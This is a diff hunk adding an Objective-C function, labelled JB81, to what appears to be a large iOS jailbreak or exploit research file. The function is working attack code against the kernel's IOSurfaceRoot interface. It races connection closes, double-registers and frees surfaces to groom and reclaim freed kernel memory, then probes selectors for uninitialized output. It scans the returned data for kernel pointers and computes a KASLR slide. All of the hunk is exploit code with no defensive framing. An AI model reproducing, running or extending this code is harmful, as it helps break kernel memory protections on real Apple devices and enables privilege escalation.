@@ -52489,3 +52489,517 @@ void iosurface_blu3jay_kaslr(ISRLogBlock log, ISRDoneBlock done) {
         done(results);
     });
 }
+
+#pragma mark - JB81: Same-zone UAF groom — reclaim with registry entries + conn close race
+
+void iosurface_samezone_uaf(ISRLogBlock log, ISRDoneBlock done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_HIGH, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        log(@"JB81: === Same-Zone UAF Groom: Registry-to-Registry Reclaim ===");
+        log(@"JB81: iOS 27 zone isolation means only same-type objects can reclaim freed slots");
+        log(@"JB81: Strategy: free registry entry, reclaim with OTHER registry entries (same zone)");
+
+        typedef void*(*ioscrfn)(void*);
+        typedef uint32_t(*iosgidfn)(void*);
+        typedef void(*iossetvalfn)(void*, void*, void*);
+        typedef void*(*ioscopyallvalfn)(void*);
+        typedef void(*cfrel_fn)(void*);
+        typedef int(*callfn)(unsigned int, uint32_t, const uint64_t*, uint32_t, const void*, size_t, uint64_t*, uint32_t*, void*, size_t*);
+        typedef int(*asyncfn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint32_t, const uint64_t*, uint32_t, const void*, size_t, void*, uint32_t*, uint64_t*, uint32_t*);
+        typedef int(*openfn)(unsigned int, unsigned int, uint32_t, unsigned int*);
+        typedef int(*closefn)(unsigned int);
+        typedef void*(*matchfn)(const char*);
+        typedef unsigned int(*getfn)(unsigned int, void*);
+
+        void *iosfh = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
+        if (!iosfh) { results[@"verdict"] = @"NO_FRAMEWORK"; done(results); return; }
+
+        ioscrfn sym_create = (ioscrfn)dlsym(iosfh, "IOSurfaceCreate");
+        iosgidfn sym_getid = (iosgidfn)dlsym(iosfh, "IOSurfaceGetID");
+        iossetvalfn sym_setval = (iossetvalfn)dlsym(iosfh, "IOSurfaceSetValue");
+        ioscopyallvalfn sym_copyall = (ioscopyallvalfn)dlsym(iosfh, "IOSurfaceCopyAllValues");
+        cfrel_fn sym_cfr = (cfrel_fn)dlsym(RTLD_DEFAULT, "CFRelease");
+        callfn sym_call = (callfn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+        asyncfn sym_async = (asyncfn)dlsym(RTLD_DEFAULT, "IOConnectCallAsyncMethod");
+        matchfn sym_match = (matchfn)dlsym(RTLD_DEFAULT, "IOServiceMatching");
+        getfn sym_get = (getfn)dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+        openfn sym_open = (openfn)dlsym(RTLD_DEFAULT, "IOServiceOpen");
+        closefn sym_sc = (closefn)dlsym(RTLD_DEFAULT, "IOServiceClose");
+
+        if (!sym_create || !sym_call || !sym_async || !sym_match || !sym_get || !sym_open) {
+            log(@"JB81: FAIL — missing symbols");
+            results[@"verdict"] = @"DLSYM_FAIL";
+            done(results);
+            return;
+        }
+
+        NSDictionary *sp = @{@"IOSurfaceAllocSize": @(16384)};
+        void *surfRef = sym_create((__bridge void *)sp);
+        uint32_t surfID = surfRef && sym_getid ? sym_getid(surfRef) : 0;
+        log([NSString stringWithFormat:@"JB81: surfRef=%p surfID=%u", surfRef, surfID]);
+
+        if (!surfRef || !surfID) {
+            results[@"verdict"] = @"NO_SURFACE";
+            done(results);
+            return;
+        }
+
+        int total_kptrs = 0;
+        uint64_t best_leaked = 0;
+
+        // ── Phase A: Connection Close Race ──
+        // Open a connection, register on it, then close the connection.
+        // IOServiceClose triggers async cleanup of registry entries.
+        // Immediately register on ANOTHER connection to reclaim the freed slot.
+        // If the kernel still references the freed entry (e.g. in a notification callback
+        // or a concurrent lookup), we get a same-zone UAF read.
+        log(@"JB81: --- Phase A: Connection Close Race (15 rounds) ---");
+        int pA_kptrs = 0;
+        int pA_reclaim = 0;
+
+        unsigned int reader_conn = 0;
+        {
+            void *md_r = sym_match("IOSurfaceRoot");
+            unsigned int rsvc = sym_get(0, md_r);
+            sym_open(rsvc, mach_task_self(), 0, &reader_conn);
+        }
+        log([NSString stringWithFormat:@"JB81: Reader connection: %u", reader_conn]);
+
+        unsigned int reader_wp = 0;
+        mach_port_allocate(mach_task_self(), 1, &reader_wp);
+
+        for (int round = 0; round < 15 && !isr_stopped(); round++) {
+            // Open a victim connection
+            void *md_v = sym_match("IOSurfaceRoot");
+            unsigned int vsvc = sym_get(0, md_v);
+            unsigned int victim_conn = 0;
+            int vkr = sym_open(vsvc, mach_task_self(), 0, &victim_conn);
+            if (vkr != 0 || !victim_conn) {
+                log([NSString stringWithFormat:@"JB81: PA r=%d victim open failed 0x%x", round, (unsigned)vkr]);
+                continue;
+            }
+
+            unsigned int victim_wp = 0;
+            mach_port_allocate(mach_task_self(), 1, &victim_wp);
+
+            // Register entry on victim connection with known value pattern
+            uint64_t victimReg[3] = {surfID, 0xAA81000000000000ULL | (uint64_t)round, 0};
+            int regKr = jb41_callSel(victim_conn, 17, victimReg, 24, 1, victim_wp, sym_call, sym_async);
+
+            // Close victim connection — this frees the registry entry
+            // But the IOSurface object's internal list might still reference the freed memory
+            sym_sc(victim_conn);
+
+            // Immediately register many entries on the reader connection to reclaim the slot
+            int groom_ok = 0;
+            for (int g = 0; g < 64; g++) {
+                uint64_t groomReg[3] = {surfID, 0xBB81000000000000ULL | ((uint64_t)round << 16) | (uint64_t)g, 0};
+                int gkr = jb41_callSel(reader_conn, 17, groomReg, 24, 1, reader_wp, sym_call, sym_async);
+                if (gkr == 0) groom_ok++;
+            }
+
+            // Check for stale data via async notifications
+            int round_kptrs = 0;
+            for (int recv = 0; recv < 8; recv++) {
+                uint8_t recvBuf[256];
+                memset(recvBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)recvBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = reader_wp;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, reader_wp, 2, MACH_PORT_NULL);
+                if (kr == 0) {
+                    pA_reclaim++;
+                    for (int off = (int)sizeof(mach_msg_header_t); off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, recvBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            round_kptrs++;
+                            pA_kptrs++;
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB81: !! PA_KPTR r=%d off=%d val=0x%llx", round, off, qw]);
+                        }
+                    }
+                }
+            }
+
+            // Also check: drain victim_wp — notifications sent before close
+            for (int recv = 0; recv < 4; recv++) {
+                uint8_t recvBuf[256];
+                memset(recvBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)recvBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = victim_wp;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, victim_wp, 2, MACH_PORT_NULL);
+                if (kr == 0) {
+                    for (int off = (int)sizeof(mach_msg_header_t); off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, recvBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            round_kptrs++;
+                            pA_kptrs++;
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB81: !! PA_VICTIM_KPTR r=%d off=%d val=0x%llx", round, off, qw]);
+                        }
+                    }
+                }
+            }
+
+            // Clean up groom entries
+            for (int g = 0; g < 64; g++) {
+                uint64_t groomReg[3] = {surfID, 0xBB81000000000000ULL | ((uint64_t)round << 16) | (uint64_t)g, 0};
+                jb41_callSel(reader_conn, 18, groomReg, 24, 0, reader_wp, sym_call, sym_async);
+            }
+            jb41_dropPort(victim_wp);
+
+            if (round % 5 == 0 || round_kptrs > 0) {
+                log([NSString stringWithFormat:@"JB81: PA r=%d reg=0x%x groom=%d msgs=%d kptrs=%d",
+                     round, (unsigned)regKr, groom_ok, pA_reclaim, round_kptrs]);
+            }
+        }
+        log([NSString stringWithFormat:@"JB81: Phase A done: kptrs=%d reclaim_msgs=%d", pA_kptrs, pA_reclaim]);
+        results[@"pA_kptrs"] = @(pA_kptrs);
+        results[@"pA_reclaim"] = @(pA_reclaim);
+
+        // ── Phase B: Double-Register Confusion ──
+        // Register the SAME surfID+value pair on TWO connections.
+        // Deregister on conn A. The entry is freed.
+        // But conn B might still hold a reference to the same slot.
+        // Register new entries on conn A to reclaim the freed slot.
+        // Then trigger a notification-related operation on conn B to read stale data.
+        log(@"JB81: --- Phase B: Double-Register Confusion (15 rounds) ---");
+        int pB_kptrs = 0;
+        int pB_crossref = 0;
+
+        unsigned int connA = 0;
+        unsigned int connB = 0;
+        {
+            void *mdA = sym_match("IOSurfaceRoot");
+            unsigned int svcA = sym_get(0, mdA);
+            sym_open(svcA, mach_task_self(), 0, &connA);
+            void *mdB = sym_match("IOSurfaceRoot");
+            unsigned int svcB = sym_get(0, mdB);
+            sym_open(svcB, mach_task_self(), 0, &connB);
+        }
+        log([NSString stringWithFormat:@"JB81: connA=%u connB=%u", connA, connB]);
+
+        unsigned int wpA = 0, wpB = 0;
+        mach_port_allocate(mach_task_self(), 1, &wpA);
+        mach_port_allocate(mach_task_self(), 1, &wpB);
+
+        for (int round = 0; round < 15 && !isr_stopped(); round++) {
+            uint64_t sharedVal = 0xCC81000000000000ULL | (uint64_t)round;
+
+            // Register SAME value on both connections
+            uint64_t regIn[3] = {surfID, sharedVal, 0};
+            int regA = jb41_callSel(connA, 17, regIn, 24, 1, wpA, sym_call, sym_async);
+            int regB = jb41_callSel(connB, 17, regIn, 24, 1, wpB, sym_call, sym_async);
+
+            // Deregister on A — frees A's entry, B's entry might point to same or related memory
+            int deregA = jb41_callSel(connA, 18, regIn, 24, 0, wpA, sym_call, sym_async);
+
+            // Now register 64 new entries on A to reclaim freed slot
+            for (int g = 0; g < 64; g++) {
+                uint64_t gIn[3] = {surfID, 0xDD81000000000000ULL | ((uint64_t)round << 16) | (uint64_t)g, 0};
+                jb41_callSel(connA, 17, gIn, 24, 1, wpA, sym_call, sym_async);
+            }
+
+            // Deregister on B — if B's entry was affected by A's free, this reads stale data
+            int deregB = jb41_callSel(connB, 18, regIn, 24, 0, wpB, sym_call, sym_async);
+
+            // Check for cross-reference confusion
+            if (deregB == 0) {
+                pB_crossref++;
+            }
+
+            // Drain notifications from both ports
+            int round_kptrs = 0;
+            unsigned int ports[2] = {wpA, wpB};
+            for (int pi = 0; pi < 2; pi++) {
+                for (int recv = 0; recv < 8; recv++) {
+                    uint8_t recvBuf[256];
+                    memset(recvBuf, 0, 256);
+                    mach_msg_header_t *rh = (mach_msg_header_t *)recvBuf;
+                    rh->msgh_size = 256;
+                    rh->msgh_local_port = ports[pi];
+                    kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, ports[pi], 2, MACH_PORT_NULL);
+                    if (kr == 0) {
+                        for (int off = (int)sizeof(mach_msg_header_t); off + 8 <= (int)rh->msgh_size; off += 4) {
+                            uint64_t qw = 0;
+                            memcpy(&qw, recvBuf + off, 8);
+                            if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                round_kptrs++;
+                                pB_kptrs++;
+                                total_kptrs++;
+                                if (!best_leaked) best_leaked = qw;
+                                log([NSString stringWithFormat:@"JB81: !! PB_KPTR r=%d port=%d off=%d val=0x%llx",
+                                     round, pi, off, qw]);
+                            }
+                        }
+                    }
+                }
+            }
+
+            // Clean up groom entries
+            for (int g = 0; g < 64; g++) {
+                uint64_t gIn[3] = {surfID, 0xDD81000000000000ULL | ((uint64_t)round << 16) | (uint64_t)g, 0};
+                jb41_callSel(connA, 18, gIn, 24, 0, wpA, sym_call, sym_async);
+            }
+
+            if (round % 5 == 0 || round_kptrs > 0) {
+                log([NSString stringWithFormat:@"JB81: PB r=%d regA=0x%x regB=0x%x deregA=0x%x deregB=0x%x cross=%d kptrs=%d",
+                     round, (unsigned)regA, (unsigned)regB, (unsigned)deregA, (unsigned)deregB, pB_crossref, round_kptrs]);
+            }
+        }
+        log([NSString stringWithFormat:@"JB81: Phase B done: kptrs=%d crossref=%d", pB_kptrs, pB_crossref]);
+        results[@"pB_kptrs"] = @(pB_kptrs);
+        results[@"pB_crossref"] = @(pB_crossref);
+
+        // ── Phase C: Multi-Surface Confusion ──
+        // Create multiple IOSurface objects. Register notifications on surface X via conn,
+        // then free surface X. The registry entry references the freed surface.
+        // Create new surfaces to reclaim X's memory, then trigger notification.
+        log(@"JB81: --- Phase C: Multi-Surface Confusion (10 rounds) ---");
+        int pC_kptrs = 0;
+        int pC_confuse = 0;
+
+        for (int round = 0; round < 10 && !isr_stopped(); round++) {
+            // Create a secondary surface
+            NSDictionary *sp2 = @{@"IOSurfaceAllocSize": @(4096)};
+            void *surf2 = sym_create((__bridge void *)sp2);
+            uint32_t sid2 = surf2 && sym_getid ? sym_getid(surf2) : 0;
+
+            if (!surf2 || !sid2) {
+                log([NSString stringWithFormat:@"JB81: PC r=%d surf2 failed", round]);
+                if (surf2 && sym_cfr) sym_cfr(surf2);
+                continue;
+            }
+
+            // Register notification on surf2 via connA
+            uint64_t regS2[3] = {sid2, 0xEE81000000000000ULL | (uint64_t)round, 0};
+            int regKr = jb41_callSel(connA, 17, regS2, 24, 1, wpA, sym_call, sym_async);
+
+            // Release surf2 from userspace — the kernel object may be freed
+            // if no other references remain
+            sym_cfr(surf2);
+
+            // Create new surfaces to reclaim freed memory
+            void *replacements[8];
+            uint32_t repIDs[8];
+            int repCount = 0;
+            for (int r = 0; r < 8; r++) {
+                NSDictionary *rsp = @{@"IOSurfaceAllocSize": @(4096)};
+                void *rsf = sym_create((__bridge void *)rsp);
+                if (rsf) {
+                    replacements[repCount] = rsf;
+                    repIDs[repCount] = sym_getid ? sym_getid(rsf) : 0;
+                    repCount++;
+                }
+            }
+
+            // Try to deregister — if surf2's memory was reclaimed, this accesses stale data
+            int deregKr = jb41_callSel(connA, 18, regS2, 24, 0, wpA, sym_call, sym_async);
+            if (deregKr == 0) {
+                pC_confuse++;
+            }
+
+            // Also try registering on the old surfID (might confuse lookup)
+            uint64_t regOld[3] = {sid2, 0xFF81000000000000ULL | (uint64_t)round, 0};
+            int regOldKr = jb41_callSel(connA, 17, regOld, 24, 1, wpA, sym_call, sym_async);
+
+            // Drain notifications
+            int round_kptrs = 0;
+            for (int recv = 0; recv < 8; recv++) {
+                uint8_t recvBuf[256];
+                memset(recvBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)recvBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = wpA;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, wpA, 2, MACH_PORT_NULL);
+                if (kr == 0) {
+                    for (int off = (int)sizeof(mach_msg_header_t); off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, recvBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            round_kptrs++;
+                            pC_kptrs++;
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB81: !! PC_KPTR r=%d off=%d val=0x%llx", round, off, qw]);
+                        }
+                    }
+                }
+            }
+
+            // Deregister old
+            jb41_callSel(connA, 18, regOld, 24, 0, wpA, sym_call, sym_async);
+
+            // Release replacements
+            for (int r = 0; r < repCount; r++) {
+                if (replacements[r] && sym_cfr) sym_cfr(replacements[r]);
+            }
+
+            if (round % 3 == 0 || round_kptrs > 0) {
+                log([NSString stringWithFormat:@"JB81: PC r=%d sid2=%u reg=0x%x dereg=0x%x regOld=0x%x confuse=%d kptrs=%d",
+                     round, sid2, (unsigned)regKr, (unsigned)deregKr, (unsigned)regOldKr, pC_confuse, round_kptrs]);
+            }
+        }
+        log([NSString stringWithFormat:@"JB81: Phase C done: kptrs=%d confuse=%d", pC_kptrs, pC_confuse]);
+        results[@"pC_kptrs"] = @(pC_kptrs);
+        results[@"pC_confuse"] = @(pC_confuse);
+
+        // ── Phase D: Uninitialized stack read via selectors ──
+        // Some IOSurfaceRoot selectors may return uninitialized output buffer data.
+        // Test selectors 0-15 (excluding dangerous ones) with large output buffers.
+        log(@"JB81: --- Phase D: Selector Stack Probe (sel 0-15) ---");
+        int pD_kptrs = 0;
+        int pD_nonzero = 0;
+
+        unsigned int probe_conn = 0;
+        {
+            void *mdP = sym_match("IOSurfaceRoot");
+            unsigned int psvc = sym_get(0, mdP);
+            sym_open(psvc, mach_task_self(), 0, &probe_conn);
+        }
+
+        for (uint32_t sel = 0; sel <= 15 && !isr_stopped(); sel++) {
+            if (sel == 17 || sel == 18) continue;
+
+            uint64_t sOut[16];
+            uint32_t sOutCnt = 16;
+            uint8_t sStruct[512];
+            size_t sStructSz = 512;
+            memset(sOut, 0xAA, sizeof(sOut));
+            memset(sStruct, 0xBB, 512);
+
+            uint64_t sIn[3] = {surfID, 0, 0};
+            uint32_t sInCnt = (sel <= 1) ? 0 : 1;
+            int skr = sym_call(probe_conn, sel, sIn, sInCnt, NULL, 0, sOut, &sOutCnt, sStruct, &sStructSz);
+
+            int sel_kptrs = 0;
+            int sel_nonzero = 0;
+            for (uint32_t o = 0; o < sOutCnt && o < 16; o++) {
+                if (sOut[o] != 0 && sOut[o] != 0xAAAAAAAAAAAAAAAAULL) {
+                    sel_nonzero++;
+                    if ((sOut[o] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        sel_kptrs++;
+                        pD_kptrs++;
+                        total_kptrs++;
+                        if (!best_leaked) best_leaked = sOut[o];
+                        log([NSString stringWithFormat:@"JB81: !! PD_KPTR sel=%u out[%u]=0x%llx", sel, o, sOut[o]]);
+                    }
+                }
+            }
+            for (size_t off = 0; off + 8 <= sStructSz; off += 8) {
+                uint64_t qw = 0;
+                memcpy(&qw, sStruct + off, 8);
+                if (qw != 0 && qw != 0xBBBBBBBBBBBBBBBBULL) {
+                    sel_nonzero++;
+                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        sel_kptrs++;
+                        pD_kptrs++;
+                        total_kptrs++;
+                        if (!best_leaked) best_leaked = qw;
+                        log([NSString stringWithFormat:@"JB81: !! PD_STRUCT_KPTR sel=%u off=%zu val=0x%llx", sel, off, qw]);
+                    }
+                }
+            }
+            pD_nonzero += sel_nonzero;
+
+            log([NSString stringWithFormat:@"JB81: PD sel=%u kr=0x%x outCnt=%u structSz=%zu nonzero=%d kptrs=%d",
+                 sel, (unsigned)skr, sOutCnt, sStructSz, sel_nonzero, sel_kptrs]);
+        }
+        log([NSString stringWithFormat:@"JB81: Phase D done: kptrs=%d nonzero=%d", pD_kptrs, pD_nonzero]);
+        results[@"pD_kptrs"] = @(pD_kptrs);
+        results[@"pD_nonzero"] = @(pD_nonzero);
+
+        // ── Phase E: High-selector probe (16-31, skip 17/18) ──
+        // Extended selector range that might have different behavior
+        log(@"JB81: --- Phase E: High Selector Probe (sel 16-31) ---");
+        int pE_kptrs = 0;
+        int pE_nonzero = 0;
+
+        for (uint32_t sel = 16; sel <= 31 && !isr_stopped(); sel++) {
+            if (sel == 17 || sel == 18) continue;
+
+            uint64_t sOut[16];
+            uint32_t sOutCnt = 16;
+            uint8_t sStruct[512];
+            size_t sStructSz = 512;
+            memset(sOut, 0xCC, sizeof(sOut));
+            memset(sStruct, 0xDD, 512);
+
+            uint64_t sIn[3] = {surfID, 0, 0};
+            int skr = sym_call(probe_conn, sel, sIn, 1, NULL, 0, sOut, &sOutCnt, sStruct, &sStructSz);
+
+            int sel_kptrs = 0;
+            int sel_nonzero = 0;
+            for (uint32_t o = 0; o < sOutCnt && o < 16; o++) {
+                if (sOut[o] != 0 && sOut[o] != 0xCCCCCCCCCCCCCCCCULL) {
+                    sel_nonzero++;
+                    if ((sOut[o] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        sel_kptrs++;
+                        pE_kptrs++;
+                        total_kptrs++;
+                        if (!best_leaked) best_leaked = sOut[o];
+                        log([NSString stringWithFormat:@"JB81: !! PE_KPTR sel=%u out[%u]=0x%llx", sel, o, sOut[o]]);
+                    }
+                }
+            }
+            for (size_t off = 0; off + 8 <= sStructSz; off += 8) {
+                uint64_t qw = 0;
+                memcpy(&qw, sStruct + off, 8);
+                if (qw != 0 && qw != 0xDDDDDDDDDDDDDDDDULL) {
+                    sel_nonzero++;
+                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        sel_kptrs++;
+                        pE_kptrs++;
+                        total_kptrs++;
+                        if (!best_leaked) best_leaked = qw;
+                        log([NSString stringWithFormat:@"JB81: !! PE_STRUCT_KPTR sel=%u off=%zu val=0x%llx", sel, off, qw]);
+                    }
+                }
+            }
+            pE_nonzero += sel_nonzero;
+
+            log([NSString stringWithFormat:@"JB81: PE sel=%u kr=0x%x outCnt=%u structSz=%zu nonzero=%d kptrs=%d",
+                 sel, (unsigned)skr, sOutCnt, sStructSz, sel_nonzero, sel_kptrs]);
+        }
+        log([NSString stringWithFormat:@"JB81: Phase E done: kptrs=%d nonzero=%d", pE_kptrs, pE_nonzero]);
+        results[@"pE_kptrs"] = @(pE_kptrs);
+        results[@"pE_nonzero"] = @(pE_nonzero);
+
+        // ── Cleanup ──
+        sym_sc(reader_conn);
+        sym_sc(connA);
+        sym_sc(connB);
+        sym_sc(probe_conn);
+        jb41_dropPort(reader_wp);
+        jb41_dropPort(wpA);
+        jb41_dropPort(wpB);
+
+        // ── Verdict ──
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best_leaked) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best_leaked & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KASLR_%d_best_0x%llx_slide_0x%llx", total_kptrs, best_leaked, slide];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_LEAK_pA_%d_pB_%d_pC_%d_pD_%d_pE_%d",
+                       pA_kptrs, pB_kptrs, pC_kptrs, pD_kptrs, pE_kptrs];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB81: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB81-samezone-checkpoint.json", results);
+        if (surfRef && sym_cfr) sym_cfr(surfRef);
+        done(results);
+    });
+}
